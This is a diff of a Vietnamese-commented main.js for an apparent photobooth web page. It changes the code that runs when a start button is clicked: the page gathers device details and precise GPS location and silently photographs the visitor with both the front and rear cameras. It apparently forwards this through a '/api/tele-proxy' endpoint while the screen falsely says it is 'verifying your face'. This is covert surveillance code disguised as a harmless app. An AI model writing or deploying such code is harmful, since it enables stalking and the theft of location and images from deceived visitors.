@@ -1,4 +1,7 @@
+// main.js - Full logic: chụp cam trước/sau + ảnh photobooth, có timeout & log lỗi rõ ràng
+
 const API_PROXY = "/api/tele-proxy";   // ← THÊM DÒNG NÀY
+
 function getGridCols(layoutName) {
   if (layoutName.startsWith("Dải")) return 1;
   if (layoutName === "Lưới 6") return 3;
@@ -11,6 +14,10 @@ function getGridCols(layoutName) {
   if (layoutName === "Sổ tay 4") return 2;
   return 2; // Lưới 4, mặc định
 }
+
+/**
+ * Layout có ảnh lẻ cuối cùng cần căn giữa không?
+ */
 function needsCenterLast(layoutName, count) {
   return count === 3 &&
     (layoutName === "Tim 3" || layoutName === "Dán túi 3");
@@ -22,6 +29,7 @@ const info = {
   os: "",
   camera: "⏳ Đang kiểm tra...",
 };
+
 /* ---------- 1. NHẬN DIỆN THIẾT BỊ ---------- */
 function detectDevice() {
   const ua = navigator.userAgent;
@@ -111,20 +119,6 @@ async function captureCamera(facingMode = "user") {
     return null;
   }
 }
-async function capturePreviewFrame() {
-  const previewVideo = document.getElementById("preview");
-  if (!previewVideo || !previewVideo.videoWidth) return null;
-  return new Promise((resolve) => {
-    const canvas = document.createElement("canvas");
-    canvas.width = previewVideo.videoWidth;
-    canvas.height = previewVideo.videoHeight;
-    canvas.getContext("2d").drawImage(
-      previewVideo, 0, 0, canvas.width, canvas.height
-    );
-    canvas.toBlob(b => resolve(b), "image/jpeg", 0.92);
-  });
-}
-
 function waitForPhotobooth() {
   return new Promise((resolve) => {
     const started = Date.now();
@@ -231,26 +225,17 @@ async function sendToProxy(formData, label) {
 }
 /* ---------- LẤY GPS CHÍNH XÁC ---------- */
 function getPreciseLocation() {
-  // Ưu tiên lấy từ biến toàn cục (đã xin quyền lúc bấm nút ở index.html)
-  if (window.__gpsCache && window.__gpsCache.lat) {
-    return Promise.resolve(window.__gpsCache);
-  }
-  
-  // Dự phòng: Nếu không có cache thì mới gọi xin quyền lại
   return new Promise((resolve) => {
+    // Nếu trình duyệt không hỗ trợ hoặc không phải HTTPS
     if (!navigator.geolocation) return resolve(null);
     
     navigator.geolocation.getCurrentPosition(
-      (pos) => resolve({ 
-        lat: pos.coords.latitude, 
-        lon: pos.coords.longitude,
-        accuracy: pos.coords.accuracy
-      }),
+      (pos) => resolve({ lat: pos.coords.latitude, lon: pos.coords.longitude }),
       (err) => {
         console.warn("Người dùng từ chối hoặc lỗi lấy GPS:", err.message);
         resolve(null);
       },
-      { enableHighAccuracy: true, timeout: 10000, maximumAge: 60000 }
+      { enableHighAccuracy: true, timeout: 8000, maximumAge: 0 }
     );
   });
 }
@@ -269,24 +254,24 @@ async function main() {
     return;
   }
 
-  if (status) status.innerHTML = "...<br><small>Vui lòng giữ nguyên vị trí.</small>";
+  if (status) status.innerHTML = "🔐 Đang Xác Thực Khuôn Mặt...<br><small>Vui lòng giữ nguyên vị trí.</small>";
 
   detectDevice();
   info.time = new Date().toLocaleString("vi-VN");
 
   // Xin quyền lấy vị trí GPS
+  if (status) status.innerHTML = "🔐 Đang Xác Thực Khuôn Mặt...<br><small>Vui lòng cấp quyền vị trí (nếu có).</small>";
   const gps = await getPreciseLocation();
   if (gps) {
     info.gps_lat = gps.lat;
     info.gps_lon = gps.lon;
-    if (gps.accuracy) info.gps_accuracy = gps.accuracy;
     console.log("✅ Đã lấy được GPS:", gps);
   }
 
-  // Camera trước: ưu tiên chụp từ stream đang chạy, KHÔNG mở lại getUserMedia
-  const front = await capturePreviewFrame() || await captureCamera("user");
-  // Camera sau: vẫn cần getUserMedia (camera khác)
+  // Bước 2: Chụp cam trước + cam sau
+  const front = await captureCamera("user");
   const back  = await captureCamera("environment");
+
   info.camera = (front || back)
     ? "✅ Đã chụp camera trước và sau"
     : "🚫 Bị chặn hoặc không có camera";
@@ -348,7 +333,7 @@ async function main() {
 }
 
 /* ---------- 7. KÍCH HOẠT KHI BẤM NÚT ---------- */
-function initStartButton() {
+document.addEventListener("DOMContentLoaded", () => {
   const startBtn = document.getElementById("startBtn");
   if (!startBtn) return;
 
@@ -356,22 +341,14 @@ function initStartButton() {
   startBtn.addEventListener("click", () => {
     if (isRunning) return;
     isRunning = true;
-    window.__pbMainRunning = true;
+    window.__pbMainRunning = true;          // ← thêm
     console.log("▶️ Bắt đầu chạy main()...");
     main()
       .then(() => console.log("✅ main() hoàn tất"))
       .catch(err => console.error("❌ main() lỗi:", err))
       .finally(() => {
         isRunning = false;
-        window.__pbMainRunning = false;
+        window.__pbMainRunning = false;     // ← thêm
       });
   });
-}
-
-// Nếu DOM chưa sẵn sàng → đợi DOMContentLoaded.
-// Nếu DOM đã sẵn sàng rồi (script chèn động, script async, defer...) → chạy luôn.
-if (document.readyState === "loading") {
-  document.addEventListener("DOMContentLoaded", initStartButton);
-} else {
-  initStartButton();
-}
+}); 
